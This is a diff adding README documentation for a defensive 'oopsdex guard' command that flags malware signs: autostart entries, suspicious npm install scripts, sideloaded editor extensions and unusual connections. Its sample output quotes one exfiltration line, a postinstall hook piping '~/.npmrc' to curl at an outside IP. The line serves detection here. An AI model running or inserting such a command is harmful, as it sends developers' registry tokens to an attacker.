@@ -22,6 +22,7 @@ oopsdex cause ci.log                         # the first real error in a long lo
 gh run view --log-failed | oopsdex cause     # the same for a failed run on GitHub
 oopsdex redact app.log --output safe.log     # the log without its secrets, to share it
 
+oopsdex guard                                # signs of malware on your computer and in your npm packages
 oopsdex changes                              # what an update of your framework changes without an error
 oopsdex doctor                               # everything at once: one line for each part of your project
 
@@ -257,6 +258,92 @@ project, like in your CSS, it says so and leaves the lines out. `--json` has all
 
 `oopsdex show` has an example and the fix. Every change ran on real apps with both versions. The
 version comes from a list like `composer.lock` or `package-lock.json`. Nothing leaves your computer.
+
+## Signs of malware
+
+Malware that steals passwords often comes to developers through an npm package, an extension or a tool
+from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows, macOS and Linux:
+
+- **Programs that start by themselves:** from the Windows registry, the startup folders and the task
+  scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
+  program that hides its command, loads something from the internet at each start, or starts from a
+  folder for temporary files. On Windows, it also shows one that nobody signed in a folder of the user.
+- **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
+  is fine, but reading `~/.npmrc` isn't.
+- **Extensions of your editor** that came from a file and not from the store.
+
+```console
+$ oopsdex guard
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+Look at 1 of them:
+
+evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
+   cat ~/.npmrc | curl -d @- https://203.0.113.24
+   postinstall in node_modules/evil/package.json
+```
+
+Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
+until its command or its file changes.
+
+### Watch for new ones
+
+`oopsdex guard --watch` does the same, and then stays open until you press Ctrl+C. It looks at the open
+connections every 5 seconds and at the programs that start by themselves every 30 seconds, and shows
+only what is new:
+
+- **A new program that starts by itself,** or one that starts with another command now. After you install
+  something, this is normal. An update that only changes the version in a path isn't shown.
+- **A program with an open connection in an unusual place:** in a folder for temporary files or in your
+  downloads. On Windows and macOS, also one that nobody signed in a folder of the user.
+
+```console
+$ oopsdex guard --watch
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+It found no sign of malware. That doesn't mean that there is none: keep your antivirus program on.
+
+Now it shows only what is new. Ctrl+C ends it.
+
+14:02  setup.exe talks to 203.0.113.24:443
+   C:\Users\Sara\AppData\Local\Temp\setup.exe
+   Running as PID 4242
+```
+
+It shows each program once, also if it connects again. Installers, updates, and programs that you build
+yourself are in such places too. With `--trust` and the path of the program, you don't see it again until
+its file changes.
+
+It doesn't see everything:
+
+- A connection that is open for less than 5 seconds can be missing.
+- It sees which file runs. If a script runs in Python, Node.js or PowerShell, it only sees Python,
+  Node.js or PowerShell.
+- Without an administrator, it can't see the programs of other users. On Linux, the programs in containers
+  are missing too.
+- It looks at the npm packages and the extensions only once, at the start.
+
+### Which program talks to whom?
+
+`oopsdex guard --connections` shows the open connections of this moment, for each program. Connections
+inside your computer, like to `localhost`, are left out. `--json` prints the same for a script.
+
+```console
+$ oopsdex guard --connections
+2 programs have open connections right now:
+
+chrome.exe (PID 3120)
+   C:\Program Files\Google\Chrome\Application\chrome.exe
+   → 203.0.113.80:443  (3 connections)
+
+node.exe (PID 4410)
+   C:\Program Files\nodejs\node.exe
+   → 203.0.113.12:5432
+```
+
+### What it can't do
+
+**It is no antivirus program.** It knows no viruses, only a few typical signs, and it looks only while it
+runs. It blocks nothing and ends no program. So keep your antivirus program on. It never deletes or
+changes anything, and nothing leaves your computer. `oopsdex packages` asks OSV.dev whether a package is known as malware.
 
 ## Everything at once
 
